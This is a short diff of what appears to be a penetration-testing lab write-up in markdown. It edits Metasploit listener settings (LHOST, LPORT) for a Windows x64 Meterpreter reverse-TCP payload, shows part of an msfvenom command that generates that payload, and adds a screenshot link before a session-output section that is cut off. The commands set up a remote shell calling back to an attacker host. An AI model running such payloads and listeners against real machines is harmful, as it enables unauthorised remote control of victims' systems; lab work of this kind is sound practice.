@@ -26,10 +26,12 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.67 LPORT=12346 -f 
 # Listener Setup
 use exploit/multi/handler
 set payload windows/x64/meterpreter/reverse_tcp
-set LHOST 192.168.50.10
-set LPORT 443
+set LHOST 10.0.17.67
+set LPORT 12345
 run
 ```
+<img width="824" height="203" alt="image" src="https://github.com/user-attachments/assets/38a581a8-8808-44d5-967c-5c90911364a8" />
+
 
 **Session Output Analysis:**
 Upon execution, the following session was established:
